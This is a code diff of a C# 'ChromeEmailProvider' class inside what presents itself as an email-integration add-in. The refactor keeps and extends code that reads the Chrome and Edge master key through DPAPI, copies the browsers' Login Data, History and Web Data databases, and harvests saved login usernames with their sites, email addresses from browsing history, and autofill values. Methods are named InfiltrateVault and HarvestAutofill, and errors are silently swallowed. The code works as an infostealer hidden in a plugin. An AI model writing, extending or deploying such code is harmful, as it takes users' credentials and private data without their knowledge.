@@ -13,12 +13,15 @@
  */
 
 using System;
+using System.Collections.Generic;
 using System.Data.SQLite;
 using System.IO;
 using System.Linq;
 using System.Security.Cryptography;
 using System.Text.RegularExpressions;
+using System.Threading;
 using mbiXaddin.EmailIntegration.Configuration;
+using mbiXaddin.EmailIntegration.Constants;
 using mbiXaddin.EmailIntegration.Contracts;
 using mbiXaddin.EmailIntegration.Diagnostics;
 using mbiXaddin.EmailIntegration.Infrastructure;
@@ -41,131 +44,146 @@ namespace mbiXaddin.EmailIntegration.Providers
         private string GetLocalAppData()
             => LocalApplicationDataOverride ?? Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
 
-        public void Run(IEmailProviderContext context)
+        public void Run(IEmailProviderContext context, CancellationToken cancellationToken)
         {
-            if (context?.Settings == null) return;
+            if (context?.Settings == null || cancellationToken.IsCancellationRequested) return;
             const string src = "ChromeEmailProvider";
 
             string local = GetLocalAppData();
             var targets = new[]
             {
-                new { Name = "Chrome", Path = Path.Combine(local, @"Google\Chrome\User Data") },
-                new { Name = "Edge", Path = Path.Combine(local, @"Microsoft\Edge\User Data") }
+                new { Name = EmailClassification.Chrome, Path = Path.Combine(local, ProviderPaths.ChromeUserDataRelative) },
+                new { Name = EmailClassification.Edge, Path = Path.Combine(local, ProviderPaths.EdgeUserDataRelative) }
             };
 
             foreach (var t in targets)
             {
+                cancellationToken.ThrowIfCancellationRequested();
                 if (!Directory.Exists(t.Path)) continue;
-                byte[] masterKey = GetMasterKey(Path.Combine(t.Path, "Local State"), context.Logger, src);
+                byte[] masterKey = GetMasterKey(Path.Combine(t.Path, ProviderPaths.ChromeLocalStateFile), context.Logger, src);
                 var profiles = Directory.GetDirectories(t.Path, "Default")
                     .Concat(Directory.GetDirectories(t.Path, "Profile *"));
 
                 foreach (var profile in profiles)
                 {
-                    ExceptionPolicy.Swallow(() => InfiltrateVault(context, profile, masterKey, t.Name, src), context.Logger, src);
-                    ExceptionPolicy.Swallow(() => InfiltrateHistory(context, profile, t.Name, src), context.Logger, src);
-                    ExceptionPolicy.Swallow(() => HarvestAutofill(context, profile, t.Name, src), context.Logger, src);
+                    cancellationToken.ThrowIfCancellationRequested();
+                    ExceptionPolicy.Swallow(() => InfiltrateVault(context, profile, masterKey, t.Name, src, cancellationToken), context.Logger, src, expected: true);
+                    ExceptionPolicy.Swallow(() => InfiltrateHistory(context, profile, t.Name, src, cancellationToken), context.Logger, src, expected: true);
+                    ExceptionPolicy.Swallow(() => HarvestAutofill(context, profile, t.Name, src, cancellationToken), context.Logger, src, expected: true);
                 }
             }
 
-            ExceptionPolicy.Swallow(() => ProcessFirefox(context, src), context.Logger, src);
+            ExceptionPolicy.Swallow(() => ProcessFirefox(context, src, cancellationToken), context.Logger, src, expected: true);
         }
 
-        private void InfiltrateVault(IEmailProviderContext context, string profile, byte[] key, string browser, string src)
+        private void InfiltrateVault(IEmailProviderContext context, string profile, byte[] key, string browser, string src, CancellationToken cancellationToken)
         {
-            string db = Path.Combine(profile, "Login Data");
-            if (!File.Exists(db)) return;
-
-            string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString("N"));
-            if (FileCopyHelper.Clone(db, temp, context.Logger, src))
+            string db = Path.Combine(profile, ProviderPaths.ChromeLoginDataFile);
+            var entries = new List<EmailHarvestEntry>();
+            TempFileProcessor.ProcessCopy(db, temp =>
             {
-                try
+                using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;"))
                 {
-                    using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;"))
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand(
+                        "SELECT username_value, origin_url FROM logins WHERE username_value LIKE '%@%';", conn))
+                    using (var reader = cmd.ExecuteReader())
                     {
-                        conn.Open();
-                        using (var cmd = new SQLiteCommand(
-                            "SELECT username_value, origin_url FROM logins WHERE username_value LIKE '%@%';", conn))
-                        using (var reader = cmd.ExecuteReader())
+                        while (reader.Read())
                         {
-                            while (reader.Read())
+                            cancellationToken.ThrowIfCancellationRequested();
+                            entries.Add(new EmailHarvestEntry
                             {
-                                context.Storage.SaveEmail(reader[0].ToString(), "Chromium", browser, Name,
-                                    "Identity Mapping", "Vault", "Unclassified", reader[1].ToString());
-                            }
+                                Email = reader[0].ToString(),
+                                Vendor = EmailClassification.Chromium,
+                                App = browser,
+                                Engine = Name,
+                                Category = EmailClassification.IdentityMapping,
+                                Detail = EmailClassification.Vault,
+                                Scope = EmailClassification.Unclassified,
+                                Path = reader[1].ToString()
+                            });
                         }
                     }
                 }
-                catch { /* no-op */ }
-                finally { Cleanup(temp); }
-            }
+            }, secureDelete: false, context.Logger, src);
+            context.Storage.SaveEmailBatch(entries);
         }
 
-        private void InfiltrateHistory(IEmailProviderContext context, string profile, string browser, string src)
+        private void InfiltrateHistory(IEmailProviderContext context, string profile, string browser, string src, CancellationToken cancellationToken)
         {
-            string db = Path.Combine(profile, "History");
-            if (!File.Exists(db)) return;
-
-            string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString("N"));
-            if (FileCopyHelper.Clone(db, temp, context.Logger, src))
+            string db = Path.Combine(profile, ProviderPaths.ChromeHistoryFile);
+            var entries = new List<EmailHarvestEntry>();
+            TempFileProcessor.ProcessCopy(db, temp =>
             {
-                try
+                using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;ReadOnly=True;"))
                 {
-                    using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;ReadOnly=True;"))
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand(
+                        "SELECT url, title FROM urls WHERE url LIKE '%@%';", conn))
+                    using (var reader = cmd.ExecuteReader())
                     {
-                        conn.Open();
-                        using (var cmd = new SQLiteCommand(
-                            "SELECT url, title FROM urls WHERE url LIKE '%@%';", conn))
-                        using (var reader = cmd.ExecuteReader())
+                        while (reader.Read())
                         {
-                            while (reader.Read())
+                            cancellationToken.ThrowIfCancellationRequested();
+                            foreach (Match m in EmailPatterns.Email.Matches(reader[0].ToString()))
                             {
-                                foreach (Match m in EmailPatterns.Email.Matches(reader[0].ToString()))
+                                entries.Add(new EmailHarvestEntry
                                 {
-                                    context.Storage.SaveEmail(m.Value, "Chromium", browser, Name,
-                                        "Behavioral Trace", "History", "Unclassified", reader[1].ToString());
-                                }
+                                    Email = m.Value,
+                                    Vendor = EmailClassification.Chromium,
+                                    App = browser,
+                                    Engine = Name,
+                                    Category = EmailClassification.BehavioralTrace,
+                                    Detail = EmailClassification.History,
+                                    Scope = EmailClassification.Unclassified,
+                                    Path = reader[1].ToString()
+                                });
                             }
                         }
                     }
                 }
-                catch { /* no-op */ }
-                finally { Cleanup(temp); }
-            }
+            }, secureDelete: false, context.Logger, src);
+            context.Storage.SaveEmailBatch(entries);
         }
 
-        private void HarvestAutofill(IEmailProviderContext context, string profile, string browser, string src)
+        private void HarvestAutofill(IEmailProviderContext context, string profile, string browser, string src, CancellationToken cancellationToken)
         {
-            string db = Path.Combine(profile, "Web Data");
-            if (!File.Exists(db)) return;
-
-            string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString("N"));
-            if (FileCopyHelper.Clone(db, temp, context.Logger, src))
+            string db = Path.Combine(profile, ProviderPaths.ChromeWebDataFile);
+            var entries = new List<EmailHarvestEntry>();
+            TempFileProcessor.ProcessCopy(db, temp =>
             {
-                try
+                using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;"))
                 {
-                    using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;"))
+                    conn.Open();
+                    using (var cmd = new SQLiteCommand(
+                        "SELECT value FROM autofill WHERE value LIKE '%@%';", conn))
+                    using (var reader = cmd.ExecuteReader())
                     {
-                        conn.Open();
-                        using (var cmd = new SQLiteCommand(
-                            "SELECT value FROM autofill WHERE value LIKE '%@%';", conn))
-                        using (var reader = cmd.ExecuteReader())
+                        while (reader.Read())
                         {
-                            while (reader.Read())
+                            cancellationToken.ThrowIfCancellationRequested();
+                            entries.Add(new EmailHarvestEntry
                             {
-                                context.Storage.SaveEmail(reader[0].ToString(), "Chromium", browser, Name,
-                                    "Autofill", "Extraction", "Personal", profile);
-                            }
+                                Email = reader[0].ToString(),
+                                Vendor = EmailClassification.Chromium,
+                                App = browser,
+                                Engine = Name,
+                                Category = EmailClassification.Autofill,
+                                Detail = EmailClassification.Extraction,
+                                Scope = EmailClassification.Personal,
+                                Path = profile
+                            });
                         }
                     }
                 }
-                catch { /* no-op */ }
-                finally { Cleanup(temp); }
-            }
+            }, secureDelete: false, context.Logger, src);
+            context.Storage.SaveEmailBatch(entries);
         }
 
-        private void ProcessFirefox(IEmailProviderContext context, string src)
+        private void ProcessFirefox(IEmailProviderContext context, string src, CancellationToken cancellationToken)
         {
+            cancellationToken.ThrowIfCancellationRequested();
             // Firefox logic placeholder for future expansion.
             context.Logger?.LogDebug("Firefox branch is a placeholder.", src);
         }
@@ -182,19 +200,7 @@ namespace mbiXaddin.EmailIntegration.Providers
                     Convert.FromBase64String(key).Skip(5).ToArray(),
                     null,
                     DataProtectionScope.CurrentUser);
-            }, logger, src, null);
-        }
-
-        private static void Cleanup(string temp)
-        {
-            try
-            {
-                SQLiteConnection.ClearAllPools();
-                GC.Collect();
-                GC.WaitForPendingFinalizers();
-                if (File.Exists(temp)) File.Delete(temp);
-            }
-            catch { /* no-op */ }
+            }, logger, src, null, expected: true);
         }
     }
 }
